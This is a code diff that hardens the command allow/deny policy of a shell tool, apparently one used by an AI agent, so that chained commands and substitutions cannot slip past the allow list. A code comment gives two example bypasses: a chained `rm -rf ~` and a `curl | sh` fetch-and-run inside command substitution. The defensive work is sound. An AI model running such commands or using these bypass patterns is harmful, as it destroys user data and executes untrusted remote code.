@@ -35,10 +35,17 @@ var toolParameters = json.RawMessage(`{
 }`)
 
 // Policy 控制哪些命令可以执行。
-// 评估顺序:允许列表优先 → 拒绝列表 → 默认放行。
+//
+// 命令先按 && || | ; & 换行 拆成子命令,评估顺序:
+//  1. 每个子命令都命中允许列表 → 允许(含命令替换、写文件重定向等的命令不走这一步);
+//  2. 整条命令或任一子命令命中拒绝列表 → 拒绝;
+//  3. 默认:放行;DefaultDeny 时拒绝。
+//
+// 因此 `^ls\b` 不会放行 `ls && rm -rf ~`,`^echo\b` 也不会放行 `echo $(curl x | sh)`。
 type Policy struct {
-	allows []policyPattern
-	denies []policyPattern
+	allows      []policyPattern
+	denies      []policyPattern
+	defaultDeny bool
 }
 
 type policyPattern struct {
@@ -48,13 +55,15 @@ type policyPattern struct {
 
 // PolicyConfig 配置命令策略。
 type PolicyConfig struct {
-	AllowList []string // 正则。匹配任一则直接允许。
-	DenyList  []string // 正则。匹配任一则拒绝。
+	AllowList []string // 正则,逐个子命令匹配。所有子命令都命中才允许。
+	DenyList  []string // 正则,对整条命令和每个子命令匹配,命中任一则拒绝。
+	// DefaultDeny 为 true 时,未被允许列表覆盖的命令一律拒绝(纯白名单模式)。
+	DefaultDeny bool
 }
 
 // NewPolicy 从配置创建 Policy。
 func NewPolicy(cfg PolicyConfig) (*Policy, error) {
-	p := &Policy{}
+	p := &Policy{defaultDeny: cfg.DefaultDeny}
 	for _, pat := range cfg.AllowList {
 		re, err := regexp.Compile(pat)
 		if err != nil {
@@ -81,17 +90,52 @@ func (p *Policy) Evaluate(command string) (bool, string) {
 	if p == nil {
 		return true, ""
 	}
-	for _, allow := range p.allows {
-		if allow.re.MatchString(command) {
-			return true, fmt.Sprintf("matched allow pattern %q", allow.pattern)
+	segments, opaque := splitCommand(command)
+	if !opaque && len(segments) > 0 {
+		matched := make([]string, 0, len(segments))
+		for _, seg := range segments {
+			pat, ok := matchAny(p.allows, seg)
+			if !ok {
+				break
+			}
+			matched = append(matched, pat)
+		}
+		if len(matched) == len(segments) {
+			return true, fmt.Sprintf("matched allow pattern %s", strings.Join(quoteAll(matched), ", "))
 		}
 	}
-	for _, deny := range p.denies {
-		if deny.re.MatchString(command) {
-			return false, fmt.Sprintf("matched deny pattern %q", deny.pattern)
+	if pat, ok := matchAny(p.denies, command); ok {
+		return false, fmt.Sprintf("matched deny pattern %q", pat)
+	}
+	for _, seg := range segments {
+		if pat, ok := matchAny(p.denies, seg); ok {
+			return false, fmt.Sprintf("matched deny pattern %q in %q", pat, seg)
 		}
+	}
+	if p.defaultDeny {
+		if opaque {
+			return false, "command uses substitution, subshell or file redirection; not covered by allow list"
+		}
+		return false, "not covered by allow list"
 	}
 	return true, ""
+}
+
+func matchAny(patterns []policyPattern, s string) (string, bool) {
+	for _, pp := range patterns {
+		if pp.re.MatchString(s) {
+			return pp.pattern, true
+		}
+	}
+	return "", false
+}
+
+func quoteAll(ss []string) []string {
+	out := make([]string, len(ss))
+	for i, s := range ss {
+		out[i] = fmt.Sprintf("%q", s)
+	}
+	return out
 }
 
 // Config 是 shell tool 的配置。
@@ -145,15 +189,33 @@ func New(cfg Config) agent.Tool {
 	return newShellTool(cfg, defaultExecutor)
 }
 
-func newShellTool(cfg Config, exec executor) agent.Tool {
-	shell := cfg.Shell
+func (c Config) shellCommand() (string, []string) {
+	shell := c.Shell
 	if shell == "" {
 		shell = defaultShell
 	}
-	shellArgs := cfg.ShellArgs
+	shellArgs := c.ShellArgs
 	if len(shellArgs) == 0 {
 		shellArgs = []string{"-c"}
 	}
+	return shell, shellArgs
+}
+
+// checkCommand 去掉首尾空白后按 Policy 预检;无 Policy 时只拒绝空命令。
+func (c Config) checkCommand(command string) (string, error) {
+	command = strings.TrimSpace(command)
+	if c.Policy != nil {
+		if ok, reason := c.Policy.Evaluate(command); !ok {
+			return "", fmt.Errorf("shelltool: command denied: %s", reason)
+		}
+	} else if command == "" {
+		return "", fmt.Errorf("shelltool: command denied: empty command")
+	}
+	return command, nil
+}
+
+func newShellTool(cfg Config, exec executor) agent.Tool {
+	shell, shellArgs := cfg.shellCommand()
 	maxOutput := cfg.MaxOutput
 	if maxOutput <= 0 {
 		maxOutput = defaultMaxOutput
@@ -171,13 +233,9 @@ func newShellTool(cfg Config, exec executor) agent.Tool {
 			}
 		}
 
-		command := strings.TrimSpace(in.Command)
-		if cfg.Policy != nil {
-			if ok, reason := cfg.Policy.Evaluate(command); !ok {
-				return "", fmt.Errorf("shelltool: command denied: %s", reason)
-			}
-		} else if command == "" {
-			return "", fmt.Errorf("shelltool: command denied: empty command")
+		command, err := cfg.checkCommand(in.Command)
+		if err != nil {
+			return "", err
 		}
 
 		runCtx, cancel := context.WithTimeout(ctx, time.Duration(timeout)*time.Second)
